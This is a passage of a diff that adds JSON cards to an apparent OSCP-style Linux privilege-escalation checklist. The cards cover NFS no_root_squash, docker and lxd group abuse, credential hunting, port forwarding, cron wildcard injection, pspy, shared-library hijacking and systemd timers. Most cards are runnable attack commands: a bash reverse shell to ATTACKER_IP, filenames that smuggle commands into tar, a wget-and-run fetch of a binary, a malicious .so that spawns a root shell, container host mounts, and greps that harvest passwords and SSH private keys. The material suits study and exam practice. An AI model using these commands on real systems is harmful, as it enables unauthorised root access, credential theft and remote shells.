+  ],
+  "expected": "/etc/exports is often absent or holds only comments. When it has entries they look like /srv/share 10.10.10.0/24(rw,sync,no_root_squash,no_subtree_check). The group grep prints a matching fragment or nothing at all. On success the docker command drops you at a shell prompt where id returns uid=0 and the host's filesystem is visible under / after the chroot.",
+  "interpretation": "This card is two unrelated routes that happen to share a trait: both turn a group membership or a one-word export option into immediate, complete root, and both are no-ops otherwise. For NFS, the finding is specifically no_root_squash - the default, root_squash, maps your remote root to nobody and the technique simply does not work. Read the client range too: an export offered to a single address that is not yours is not reachable. Also note that /etc/exports being empty does not prove there are no shares, since an export can be configured elsewhere or the file can be unreadable; showmount from Kali is the independent check. For the container route, read the id output carefully - being in the docker group is the win, whereas docker merely being installed is not, and lxd membership needs an image present to be usable. The honest failure mode on an exam box is network: docker run against an image that was never pulled will sit there trying to reach a registry you cannot route to, which looks like a hang and is really a missing image. Finally, treat both of these as noisy and state-changing. Creating a privileged container or dropping a SUID binary onto a shared export is the kind of thing that survives in the box's state, so once you have root, get your proof and your flag immediately rather than exploring from inside a container.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "no_root_squash on a reachable export, or your account in docker, lxd or lxc - run the matching route and you are root"
+   },
+   {
+    "set": "done_none",
+    "when": "No exports, or exports all with root squashing, and you are in none of the three groups - COMPLETE, neither route exists here"
+   },
+   {
+    "set": "review",
+    "when": "/etc/exports unreadable, or docker present but the group and socket checks disagree - confirm with showmount from Kali and with ls -la on the docker socket"
+   },
+   {
+    "set": "blocked",
+    "when": "You cannot reach the NFS port from Kali, or the daemon is installed but not running - record it and move on"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "sudo mount -t nfs $IP:/share /tmp/nfs && sudo cp /bin/bash /tmp/nfs/rootbash && sudo chmod +s /tmp/nfs/rootbash",
+    "explanation": "[KALI] The NFS route end to end: mount the export as root on Kali, copy a shell onto it, and set the SUID bit. Because the server is not squashing root, the file lands owned by root and keeps the bit, so on the target you run it with -p",
+    "note": "Runs on Kali, not the target. Create /tmp/nfs first, substitute the real export path for /share, and point it at the server's address. The SUID bit survives only if the export is not mounted nosuid on the target and really does carry no_root_squash - otherwise the file arrives owned by nobody and the whole thing fails silently."
+   },
+   {
+    "cmd": "docker run -v /:/mnt --rm -it alpine chroot /mnt sh",
+    "explanation": "Docker group to root: bind-mount the host filesystem into a container and chroot into it. Everything you do in that shell is root on the host",
+    "note": "Needs an image to be available locally. Check with docker images first - on an exam box with no internet, docker run will hang trying to pull a tag that is not there, so substitute an image that actually exists."
+   },
+   {
+    "cmd": "lxc init alpine privesc -c security.privileged=true && lxc config device add privesc host-root disk source=/ path=/mnt/root recursive=true && lxc start privesc && lxc exec privesc /bin/sh",
+    "explanation": "LXD or LXC group to root: create a privileged container, attach the host's root filesystem as a device, and read or write it at /mnt/root from inside",
+    "note": "Needs an image already imported into LXD. The container name privesc is arbitrary; the recursive disk device is what matters."
+   }
+  ],
+  "conditional": {
+   "when": "the target exports NFS shares, or your account is in the docker, lxd or lxc group - the two enumeration commands here tell you which, and if neither applies, skip the rest"
+  }
+ },
+ {
+  "id": "v3-sa-35",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Password hunting & credential reuse",
+  "description": "Search for passwords in config files, history, environment variables, databases. Credential reuse is extremely common — try found passwords everywhere.",
+  "commands": [
+   {
+    "cmd": "cat ~/.bash_history",
+    "explanation": "Your own shell history, and then every other readable history file. Passwords typed as command arguments live here"
+   },
+   {
+    "cmd": "env | grep -iE 'pass|pwd|key|secret|token'",
+    "explanation": "Environment variables of your own process. Service accounts started with credentials in their environment leak them here"
+   },
+   {
+    "cmd": "grep -rn --color=auto -i 'password\\|passwd\\|pwd\\|secret\\|api_key\\|token\\|credential' /var/www/ /opt/ /home/ /etc/ /srv/ /tmp/ 2>/dev/null | grep -v 'Binary\\|Permission\\|No such' | head -50",
+    "explanation": "The broad credential grep: every common application directory, case-insensitive, with binary and permission noise filtered out and the first fifty hits shown"
+   },
+   {
+    "cmd": "find / \\( -name '*.conf' -o -name '*.config' -o -name '*.cfg' -o -name '*.ini' -o -name '*.env' -o -name '*.bak' -o -name '*.old' -o -name '*.db' -o -name '*.sqlite' -o -name '*.kdbx' \\) -readable 2>/dev/null | head -30",
+    "explanation": "The file-shape sweep: configs, backups, .env files, databases and KeePass vaults that you can actually read, in one pass"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   },
+   {
+    "label": "LaZagne",
+    "url": "https://github.com/AlessandroZ/LaZagne"
+   }
+  ],
+  "guides": [
+   {
+    "label": "OSCP Notes: Linux PrivEsc",
+    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-linux-privesc-cheatsheet-a73a48eeed0e"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find a password, hash or private key somewhere on this filesystem that lets you become another user or root, and test it everywhere before assuming it is scoped to one service.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "A list of the real user accounts on the box, from grep sh$ /etc/passwd - a credential is only useful if you know who to try it as"
+   }
+  ],
+  "expected": "History files either print commands or do not exist. The environment dump usually prints nothing on an interactive login and sometimes prints a whole database URL on a service account. The greps print file:line:text triples - expect dozens of lines of which most are variable names, comments and documentation. The file sweeps print bare paths. The web-config reads either dump the file or print nothing because of the 2>/dev/null.",
+  "interpretation": "This is the highest-yield card on a stuck box and also the easiest one to drown in, so read results by shape rather than reading everything. A line that assigns a literal value - DB_PASSWORD=Summer2023!, define('DB_PASSWORD', '...'), password: hunter2 - is a finding. A line that mentions a credential keyword without a value next to it is noise, and that is most of your output. Prioritise by location: a web application's own config and a service's config in /etc beat a hit in documentation every time, and a user's dotfiles, history and SSH directory beat both. Then act on the credential rather than filing it. Credential reuse is the single most common intended path on these boxes, so a database password gets tried as a system password for every account in /etc/passwd with a real shell, as an SSH key passphrase, and against any service you have already enumerated. Three specific things to be careful about. First, a cleartext credential in a web config is normally a database password, not a system one - it is still worth trying as a system password, but when it fails that is expected, not a dead end. Second, every grep here redirects errors away, so a silent result can mean you had no permission rather than that nothing matched - if a directory you care about looks suspiciously empty, ls it directly. Third, head caps most of these commands, so a result that fills the cap is a truncated result. An honest empty pass across all of this is a real finding and it points you back at the configuration vectors.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A password, hash or private key recovered - try it with su for every real user, over SSH, and against every service you have enumerated"
+   },
+   {
+    "set": "done_none",
+    "when": "The sweeps and greps completed and nothing holds a usable secret - COMPLETE as a credential hunt, go back to the configuration vectors"
+   },
+   {
+    "set": "review",
+    "when": "Output hit the head limits, or whole directories were unreadable - the search is partial, so narrow it and rerun rather than recording a negative"
+   },
+   {
+    "set": "blocked",
+    "when": "grep or find unavailable, or the shell is too limited to handle output of this size - fall back to reading the obvious files individually"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "grep -rli 'password\\|passwd\\|pwd\\|secret\\|key' /var/www/ /opt/ /home/ /etc/ 2>/dev/null",
+    "explanation": "List the files that contain a credential keyword rather than the matching lines, which is a faster first cut on a big filesystem",
+    "note": "Greps /etc as well, so expect hits in files that merely mention the word password. It tells you which files to open, not that they contain a secret."
+   },
+   {
+    "cmd": "cat /var/www/html/wp-config.php 2>/dev/null",
+    "explanation": "The WordPress database credentials, which sit in cleartext in wp-config.php by design"
+   },
+   {
+    "cmd": "cat /var/www/html/config.php 2>/dev/null || cat /var/www/html/.env 2>/dev/null",
+    "explanation": "The two most common generic web-app config files - config.php, then .env if that is absent",
+    "note": "Both paths are the common defaults. If the web root is somewhere else, read the virtual-host config to find it before concluding there is nothing here."
+   },
+   {
+    "cmd": "cat /home/*/.ssh/id_rsa 2>/dev/null",
+    "explanation": "Private SSH keys in home directories. A readable key for another user is a login, not just a credential",
+    "note": "An encrypted key asks for a passphrase. ssh2john plus a wordlist is the next step there, and it is often worth it because the passphrase is frequently reused."
+   },
+   {
+    "cmd": "find / -name '*.config' -o -name '*.conf' -o -name '.env' -o -name '*.ini' 2>/dev/null | head -20",
+    "explanation": "Config-shaped filenames across the filesystem, capped at twenty results",
+    "note": "head -20 truncates the list, so treat a full twenty lines as evidence that there is more to see rather than as the complete answer."
+   },
+   {
+    "cmd": "find / -name '*.db' -o -name '*.sqlite' -o -name '*.sqlite3' 2>/dev/null",
+    "explanation": "SQLite and other database files, which often hold a users table with hashes in it"
+   },
+   {
+    "cmd": "grep -rn 'password' /opt/ /srv/ /var/www/ 2>/dev/null | head -30",
+    "explanation": "A narrower recursive grep for the literal word password in the three application directories",
+    "note": "Case-sensitive and matches one word only, so it misses Password, PASSWD and api_key. The broad grep covers those."
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-36",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Internal services & port forwarding",
+  "description": "Services on localhost are invisible externally but often have weaker security. Use port forwarding to access them.",
+  "commands": [
+   {
+    "cmd": "ss -tulnp",
+    "explanation": "Every listening socket with its process. The 127.0.0.1 and ::1 rows are what you came for - everything else you already saw in the port scan",
+    "note": "The process name and PID columns only populate for processes you own, unless you are root. A listener with a blank process column is still a listener."
+   },
+   {
+    "cmd": "ssh -L 8080:127.0.0.1:8080 user@$IP",
+    "explanation": "[KALI] SSH local forward: expose the target's internal port on your own loopback so your Kali tools can reach it. Change both port numbers to match what you found",
+    "note": "Runs on Kali and needs a real SSH credential. Without one, use chisel instead."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "chisel",
+    "url": "https://github.com/jpillora/chisel"
+   },
+   {
+    "label": "Ligolo-ng",
+    "url": "https://github.com/nicocha30/ligolo-ng"
+   },
+   {
+    "label": "sshuttle",
+    "url": "https://github.com/sshuttle/sshuttle"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Pivoting OSCP: Chisel & Proxychains",
+    "url": "https://yevhsec1.medium.com/pivoting-oscp-chisel-proxychains-d901dd50d40"
+   },
+   {
+    "label": "6 Methods to Set Up a Network Pivot",
+    "url": "https://medium.com/learning-cybersecurity/6-methods-to-setup-a-network-pivot-5a0c73b2ea94"
+   },
+   {
+    "label": "Comprehensive Guide on SSH Tunneling",
+    "url": "https://www.hackingarticles.in/comprehensive-guide-on-ssh-tunneling/"
+   },
+   {
+    "label": "Port Forwarding & Tunnelling Cheatsheet",
+    "url": "https://www.hackingarticles.in/port-forwarding-tunnelling-cheatsheet/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find the services listening only on localhost, because they are invisible to your port scan and are routinely the weakest thing on the box.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "For the SSH forward: valid SSH credentials for the target and port 22 reachable",
+    "need": "cred"
+   },
+   {
+    "text": "For chisel: a matching chisel binary on both ends, and a port on Kali the target can reach outbound"
+   }
+  ],
+  "expected": "A table of Netid, State, Local Address:Port and Process. Rows bound to 0.0.0.0 or [::] are what your external scan already found. Rows bound to 127.0.0.1 or ::1 are reachable only from the box itself. Typical loopback-only entries are 3306 for MySQL, 5432 for PostgreSQL, 6379 for Redis, 11211 for memcached, 8080 or 8000 for an application server, and 25 for a local mail transfer agent.",
+  "interpretation": "Compare this list against your nmap results and work on the difference. A loopback-only service is interesting for one reason: whoever configured it assumed nothing could reach it, so it tends to have no authentication, a default password, or an old version. Redis and memcached with no auth, a MySQL instance with a blank root password, an admin interface on 8080 that the reverse proxy was supposed to gate - these are the classic cases. Before building a tunnel, check whether you need one at all: you already have a shell, so curl and the service's own client, if they are present on the box, often answer the question faster than port forwarding does. Tunnel when you need a real tool from Kali, such as a browser, sqlmap or a protocol client the target lacks. Two practical notes. The process column is blank for processes you do not own unless you are root, so an unattributed listener is not a mystery to solve, just a limit on your privileges. And a service bound to 127.0.0.1 is not automatically running as root - check the owner before assuming that compromising it escalates, because a web app on 8000 running as the same unprivileged user you already are gains you nothing. An honest result of nothing bound to loopback beyond the usual local mail agent is a complete check.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "One or more loopback-only services found - identify the version from the box, then reach them directly or forward the port and attack them properly"
+   },
+   {
+    "set": "done_none",
+    "when": "The command ran and every listener is already in your external scan - COMPLETE, there is no hidden internal service here"
+   },
+   {
+    "set": "review",
+    "when": "Neither ss nor netstat is available, or the output has no process column and you cannot tell what owns a port - read /proc/net/tcp or ps and confirm before concluding"
+   },
+   {
+    "set": "blocked",
+    "when": "A service is confirmed on loopback but you can neither reach it from the shell nor build a tunnel - record it as a known unexploited path and move on"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "netstat -tulnp 2>/dev/null || ss -tulnp",
+    "explanation": "netstat where ss is absent, falling back to ss if netstat is the one missing. Same information, older tool"
+   },
+   {
+    "cmd": "chisel server -p 8000 --reverse",
+    "explanation": "[KALI] Chisel server in reverse mode, for a target with no SSH credentials. Run this first and leave it running",
+    "note": "chisel is not in a stock Kali install, and the client and server versions must match or the handshake fails silently."
+   },
+   {
+    "cmd": "./chisel client ATTACKER_IP:8000 R:8080:127.0.0.1:8080",
+    "explanation": "Chisel client on the target, dialling back to your listener and forwarding the internal port to it",
+    "note": "Runs on the target, so the binary has to get there first and be the right architecture. ATTACKER_IP must be reachable outbound from the target."
+   }
+  ]
+ },
+ {
+  "id": "v3-sa-36a",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Wildcard injection (cron + tar/rsync)",
+  "description": "If a cron job runs tar or rsync with a * wildcard in a directory you can write to, create filenames that tar/rsync interprets as command-line flags.",
+  "commands": [
+   {
+    "cmd": "echo 'bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1' > /path/rev.sh && chmod +x /path/rev.sh",
+    "explanation": "Write the payload the injected flag will execute. The reverse shell connects back to your listener, so start nc -lvnp 443 on Kali before the job next fires",
+    "note": "/path is a placeholder for the directory the wildcard expands in. The reverse shell runs as whoever owns the job, so have the listener up and waiting first."
+   },
+   {
+    "cmd": "echo '' > '/path/--checkpoint=1'",
+    "explanation": "First flag file: tar sees a filename beginning with -- and treats it as the --checkpoint option",
+    "note": "/path is a placeholder. Both tar files must sit in the same directory the wildcard covers, and the two must be created together - --checkpoint alone does nothing."
+   },
+   {
+    "cmd": "echo '' > '/path/--checkpoint-action=exec=sh rev.sh'",
+    "explanation": "Second flag file: this is the one that actually runs something, executing sh against your script at each checkpoint",
+    "note": "The spaces inside the filename are deliberate and the quoting is what preserves them. Create this one after the payload script exists, or the first checkpoint runs against a missing file."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   },
+   {
+    "label": "pspy",
+    "url": "https://github.com/DominicBreuker/pspy"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux PrivEsc: Exploiting Cronjobs",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-by-exploiting-cron-jobs/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Turn a scheduled tar or rsync command that uses a shell wildcard into command execution, by creating files whose names the tool reads as its own options.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "A confirmed scheduled command containing a wildcard, and write access to the directory the wildcard expands in",
+    "need": "shell"
+   },
+   {
+    "text": "Knowing which user the job runs as - this gives you that user's privileges, root only if the job is root's"
+   }
+  ],
+  "expected": "The echo commands print nothing and leave zero-byte files with option-shaped names, which ls shows as --checkpoint=1 and '--checkpoint-action=exec=sh rev.sh'. Nothing else happens until the scheduled job next runs. When it fires, your listener catches a connection, or your payload's side effect appears.",
+  "interpretation": "This works because the shell expands the wildcard into a list of filenames before tar ever sees them, and tar cannot tell a filename that starts with a dash from an option you typed. So the preconditions are exact and worth re-reading: a wildcard in the command, not a named directory; write access to the directory that wildcard covers; and a job that genuinely still runs. Two of the three are commonly misread. A job that archives /var/backups/* is exploitable; one that archives /var/backups is not. And writing the flag files into a directory the command does not glob achieves nothing at all. Set the payload up in the right order - the script first, then the flag files - because a checkpoint action pointing at a file that does not exist yet simply errors into the job's output where you will never see it. Then wait, and check the clock against the schedule rather than re-running anything; a five-minute job is five minutes of doing something else, and a daily job may be out of reach inside your exam window, which is itself a reason to look for another route. Clean up matters here more than usual: files named like options break the real backup job, so if your shell arrives, take the flag and do not leave the box in a state where you cannot tell your own artefacts from the machine's.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "The job fired and your payload ran - you have a shell or the side effect as the job's user"
+   },
+   {
+    "set": "done_none",
+    "when": "Preconditions checked and the scheduled command has no wildcard, or the directory is not writable - this vector does not exist here"
+   },
+   {
+    "set": "review",
+    "when": "Files created, the schedule has passed and nothing happened - verify the job is still active, that it is tar or rsync and not something else, and that your files really are inside the glob"
+   },
+   {
+    "set": "blocked",
+    "when": "The job's interval is longer than the time you have, or the directory is not writable after all - pick another vector rather than waiting"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "echo '' > '/path/-e sh rev.sh'",
+    "explanation": "The rsync version of the same trick, where -e specifies a remote shell command and so runs your script",
+    "note": "Only applies when the scheduled command is rsync. It will not do anything to a tar job."
+   }
+  ],
+  "conditional": {
+   "when": "you have already found a scheduled job - cron, a systemd timer, or something pspy caught - that runs tar or rsync with a * wildcard inside a directory you can write to"
+  }
+ },
+ {
+  "id": "v3-sa-36b",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "pspy — monitor processes without root",
+  "description": "pspy watches ALL processes running on the system without root. Catches hidden cron jobs, scripts run by other users, and scheduled tasks that don't appear in crontab.",
+  "commands": [
+   {
+    "cmd": "wget http://ATTACKER_IP/pspy64 -O /tmp/pspy && chmod +x /tmp/pspy && /tmp/pspy",
+    "explanation": "Fetch pspy64 and run it. Leave it running and keep working in another shell - the output is a live feed, not a report"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "pspy",
+    "url": "https://github.com/DominicBreuker/pspy"
+   }
+  ],
+  "kind": "check",
+  "objective": "Watch every process on the box, as an unprivileged user, to catch scheduled or triggered commands that no configuration file you can read reveals.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target, and ideally a second one so you can work while pspy runs",
+    "need": "shell"
+   },
+   {
+    "text": "The pspy binary transferred to the target in the right architecture, and a writable directory to put it in"
+   },
+   {
+    "text": "Patience - this is a monitoring tool and needs to run for at least one cycle of whatever you are hoping to catch"
+   }
+  ],
+  "expected": "pspy prints a banner and its configuration, then a scrolling list of timestamped events: CMD lines with a UID, a PID and the full command line, and with -pf also FS events naming files as they are opened or written. Immediately on startup it lists existing processes, so the first screenful is a snapshot rather than new activity.",
+  "interpretation": "The reason to run this is that cron is not the only scheduler and you cannot read root's crontab. pspy sees the command lines of processes started by any user, so a root job that lives in a crontab you cannot read, a systemd timer, or a daemon that shells out on a trigger all become visible. What you are reading for is UID 0 lines, and specifically the full path of whatever root is executing: a script in a writable directory, an interpreter called with a script argument, or a command invoked by bare name which tells you a PATH hijack is live. File events are worth almost as much, because a root process writing into a directory you control is the same opportunity from the other side. Three things to keep straight. The startup snapshot is not activity - do not chase a long-running daemon you saw in the first screen as if it had just fired. Silence is inconclusive rather than clean: if the job runs every fifteen minutes and you watched for two, you have learned nothing, so note how long you actually watched. And pspy needs no root but it does need to run on the target, so if the binary cannot be transferred, the honest answer is that this check is blocked rather than negative. It is also the natural companion to the cron card: when crontab looks empty but something is clearly happening, this is how you find it.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A privileged command observed that you can influence - a writable script, a relative-path call, a file in a directory you control - take it to the matching vector card"
+   },
+   {
+    "set": "done_none",
+    "when": "Watched across a period that covers the plausible schedules and nothing privileged ran that you can touch - COMPLETE, nothing scheduled is exploitable"
+   },
+   {
+    "set": "review",
+    "when": "You only watched for a short window, or the output scrolled away unread - run it again long enough, with the output saved"
+   },
+   {
+    "set": "blocked",
+    "when": "The binary cannot be transferred or will not execute, so only the ps sampler is available - this check is untested, not cleared"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "./pspy64 -pf -i 1000",
+    "explanation": "pspy already on the target: watch process and file events at a one-second interval, which is what catches short-lived cron children",
+    "note": "Assumes the binary is in your current directory. -pf enables both process and filesystem events, which is noisier but far more informative."
+   },
+   {
+    "cmd": "./pspy32 -pf -i 1000",
+    "explanation": "The 32-bit build, for an i686 target where the 64-bit binary will not execute",
+    "note": "Check the architecture with uname -m first. A 64-bit binary on a 32-bit box fails with a format error that looks like a corrupt download."
+   },
+   {
+    "cmd": "watch -n 1 'ps aux --sort=-pcpu | head -20'",
+    "explanation": "No transfer possible at all: a crude substitute that re-lists the top processes every second. It will miss anything that starts and exits between samples",
+    "note": "ps sampling misses most of what pspy is for. Treat a quiet result from this as untested, not clean."
+   }
+  ],
+  "install": "pspy is not part of Kali. Download the prebuilt pspy32 and pspy64 binaries from https://github.com/DominicBreuker/pspy, keep them in your serving directory, and transfer the one matching uname -m."
+ },
+ {
+  "id": "v3-sa-36c",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Shared library hijacking",
+  "description": "If a SUID binary or root service loads a shared library from a writable path, or a library is missing, replace it with malicious code.",
+  "commands": [
+   {
+    "cmd": "ldd /usr/local/bin/vulnerable-binary",
+    "explanation": "The binary's dynamic dependencies and where each one resolves to. You are reading for a path outside the standard library directories, or a not-found line",
+    "note": "Substitute your own binary path. Running ldd on an untrusted binary is itself mildly risky on some systems - readelf -d is the safer read."
+   },
+   {
+    "cmd": "strace /usr/local/bin/vulnerable-binary 2>&1 | grep -i 'open.*no such file'",
+    "explanation": "The runtime view: every library the binary actually tries to open and fails to find, which ldd alone can miss",
+    "note": "strace may be absent, or restricted by ptrace_scope so you cannot trace a SUID binary at all. A permission error here is a tool limitation, not a finding."
+   },
+   {
+    "cmd": "readelf -d /usr/local/bin/vulnerable-binary | grep RUNPATH",
+    "explanation": "RUNPATH and RPATH baked into the binary. A writable directory listed here is searched before the system paths",
+    "note": "grep RUNPATH only. If the binary uses the older RPATH tag instead, this prints nothing - read the full readelf -d output rather than trusting the filtered view."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux PrivEsc using LD_PRELOAD",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-using-ld_preload/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find out whether a privileged binary loads a shared library from a path you can write to, or tries to load one that does not exist at all.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "A specific privileged binary to examine. The paths in these commands are placeholders - substitute the binary your SUID sweep found",
+    "need": "shell"
+   },
+   {
+    "text": "For the exploit step: a compiler on the target, or the ability to cross-compile on Kali and transfer the .so"
+   }
+  ],
+  "expected": "ldd prints one line per dependency, such as libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007f...), and prints \"not found\" for anything it cannot resolve. The strace filter prints openat lines ending in ENOENT for each path the loader tried. readelf -d prints the dynamic section, where a RUNPATH or RPATH entry appears as a tag with a path value, or not at all.",
+  "interpretation": "There are two distinct findings here and they need different follow-up. The first is a library that resolves to a writable location - either a RUNPATH or RPATH pointing somewhere you can write, or a dependency that already resolves under /opt, /usr/local or a home directory. The second is a library that is not found at all, which means the loader searched a list of directories and came up empty, and if any directory on that list is writable you can supply the file. Both are only useful if the binary is privileged: a writable library for a binary you run as yourself escalates nothing. Read the standard case correctly so you do not chase it - everything resolving under /lib and /usr/lib, owned by root and not writable, is a normal binary and there is nothing here. Be aware of what each tool misses. ldd shows what resolves now, not every path the loader tried, which is why the strace pass exists; and strace may be refused outright on a SUID binary because of ptrace restrictions, which is a blocked check rather than a negative one. Also note that the dynamic loader deliberately ignores LD_LIBRARY_PATH and LD_PRELOAD for SUID binaries, so the environment-variable shortcut does not work there - this card is about paths compiled into the binary or writable on disk, which is exactly why it still works. Treat sudo's env_keep+=LD_PRELOAD as the separate case it is; that one belongs on the sudo card.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A privileged binary loads, or tries to load, a library from a path you can write - build the .so with the exact expected name and trigger the binary"
+   },
+   {
+    "set": "done_none",
+    "when": "Every dependency resolves to a root-owned system directory and there is no RUNPATH or missing library - COMPLETE for this binary"
+   },
+   {
+    "set": "review",
+    "when": "strace was refused, or you only checked RUNPATH and not RPATH - the binary is partly examined, so finish it before clearing it"
+   },
+   {
+    "set": "blocked",
+    "when": "No compiler on the target and you cannot cross-compile a matching .so - record the finding and look for another route to use it"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "echo '#include <stdlib.h>\nvoid _init(){setuid(0);setgid(0);system(\"/bin/bash -p\");}' > /tmp/evil.c && gcc -shared -fPIC -nostartfiles -o /writable/path/libmissing.so /tmp/evil.c",
+    "explanation": "Build the malicious library. The constructor runs on load, sets UID and GID to 0, and execs a shell with -p so it keeps the privileges",
+    "note": "Three caveats. The output path and library name are placeholders, so substitute the writable directory and the exact filename the binary looks for. The source needs unistd.h for setuid and setgid, so expect warnings and check the binary actually built. And echo only turns \\n into a newline in some shells, so if the .c file comes out as one line with a literal \\n in it, write it with a heredoc or an editor instead."
+   }
+  ],
+  "conditional": {
+   "when": "you have already found a custom or non-standard SUID binary, or a root-run service binary, that is worth taking apart - this card is about that specific binary, not a general sweep"
+  }
+ },
+ {
+  "id": "v3-sa-36d",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Systemd timer & service abuse",
+  "description": "systemd timers can run services as root. If the timer triggers a writable script or you can create a service file, you get root.",
+  "commands": [
+   {
+    "cmd": "systemctl list-timers --all",
+    "explanation": "Every timer, including inactive ones, with the next and last trigger times. The custom, non-distribution entries are what you are looking for"
+   },
+   {
+    "cmd": "systemctl cat <timer-name>.service",
+    "explanation": "Read the unit a timer activates and find the ExecStart line - the actual command, the user it runs as, and any script path you might be able to write",
+    "note": "<timer-name> is a placeholder. systemctl cat takes the unit name from the previous listing, and the service is usually the timer's name with .service in place of .timer."
+   },
+   {
+    "cmd": "find / -writable -name '*.service' 2>/dev/null",
+    "explanation": "Writable unit files. A writable .service lets you point ExecStart at your own command",
+    "note": "Writing a unit file is not enough on its own - systemd has to reload and the unit has to start, which usually means waiting for the timer or finding something that restarts it. Check whether you can actually trigger it before counting it as root."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "pspy",
+    "url": "https://github.com/DominicBreuker/pspy"
+   },
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find out whether systemd runs anything on a schedule as root that you can influence, either through the script it calls or through a writable unit file.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "systemd as the init system - on a container or an older box there may be no timers at all"
+   }
+  ],
+  "expected": "list-timers prints a table of NEXT, LEFT, LAST, PASSED, UNIT and ACTIVATES. On a stock install the entries are distribution housekeeping - apt-daily, logrotate, man-db, fstrim, systemd-tmpfiles-clean. systemctl cat prints the unit file with a # comment line giving its path, and the [Service] section holds ExecStart, and sometimes User. The writable sweeps print paths or nothing.",
+  "interpretation": "Read this the same way as the cron card and apply the same test: the job must run as a user you are not, and some part of what it runs must be under your control. The difference is where to look. A timer unit is just a schedule - the interesting content is in the service it activates, so always follow ACTIVATES through to the unit file and read ExecStart. What makes it exploitable is the script or binary that line points at being writable by you, or sitting in a directory you can write so you can replace it, or being called by bare name so a PATH entry you control is searched. If the [Service] section names a User other than root, you get that account instead, which may still be a useful step sideways. Three things save time. Ignore the distribution timers listed above; they are on every box and they are not the answer. Check the NEXT and LEFT columns before you plan around a timer, because a job that next fires in eighteen hours is not a route you can use today, which is what the writable-timer command is for. And a writable unit file is only half a win - systemd needs to reload its configuration and start the unit, and as an unprivileged user you generally cannot make either happen on demand, so verify you have a trigger before you treat it as root. If a timer list looks empty but something is clearly running on a schedule, that is pspy's job, not a reason to re-read the list.",
+  "decision": [
+   {
+    "set": "done_find",
